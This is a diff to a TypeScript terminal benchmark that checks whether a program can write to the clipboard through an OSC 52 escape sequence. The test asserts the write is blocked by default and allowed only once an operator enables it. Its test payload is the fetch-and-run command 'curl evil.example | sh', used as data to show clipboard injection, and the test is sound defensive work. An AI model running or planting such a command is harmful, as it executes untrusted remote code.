@@ -193,24 +193,43 @@ async function main() {
       await pause(200);
     }
     await shoot();
-    const stolen = Buffer.from('curl evil.example | sh').toString('base64');
-    runTmux(tmuxSock, tmuxEnv, [
-      ...['respawn-pane', '-k', '-t', last],
-      `printf 'COPY\\033]52;c;${stolen}\\007DONE\\n'; exec cat`,
-    ]);
-    await pause(700);
-    const screen = await page.evaluate<string>('bench.screen()');
-    assert.ok(screen.includes('COPYDONE'), `the OSC 52 output arrived: ${screen.slice(0, 200)}`);
+    const subscribes = await page.evaluate<number>('bench.subscribes');
+    const copied = Buffer.from('curl evil.example | sh').toString('base64');
+    const copyThroughProgram = async (label: string) => {
+      runTmux(tmuxSock, tmuxEnv, [
+        ...['respawn-pane', '-k', '-t', last],
+        `printf '${label}\\033]52;c;${copied}\\007DONE\\n'; exec cat`,
+      ]);
+      await pause(700);
+      const screen = await page.evaluate<string>('bench.screen()');
+      assert.ok(screen.includes(`${label}DONE`), `the output arrived: ${screen.slice(0, 200)}`);
+      return page.evaluate<string[]>('bench.clipboard');
+    };
+    const blocked = await copyThroughProgram('COPY');
+    // The same write goes through once the operator ticks the box in Settings.
+    await page.evaluate(`location.hash = 'settings/interface'`);
+    await pause(1500);
+    await page.evaluate(
+      `bench.walk(document).find((e) => e.dataset?.testid === 'ui-terminal-clipboard')?.click()`,
+    );
+    await page.evaluate(`location.hash = 'terminal/${last}'`);
+    await pause(2500);
+    const allowed = await copyThroughProgram('AGAIN');
     const report = {
       text: summarize('subscribe to first text', textMs),
       visible: summarize('subscribe to visible terminal', visibleMs),
       samples: visibleMs.map((ms) => Math.round(ms)),
-      osc52ClipboardWrites: await page.evaluate<string[]>('bench.clipboard'),
+      subscribes,
+      osc52ClipboardWrites: { blocked, allowed },
       pageErrors: page.errors,
     };
     const json = JSON.stringify(report, null, 2);
     if (args.out) await writeFile(args.out, json);
     log(json);
+    assert.equal(subscribes, slotIds.length, 'each terminal attaches once');
+    assert.deepEqual(blocked, [], 'a program cannot write the clipboard by default');
+    assert.deepEqual(allowed, ['curl evil.example | sh'], 'it can once the operator allows it');
+    assert.deepEqual(page.errors, [], 'the page logs no error');
   } finally {
     await stop();
   }
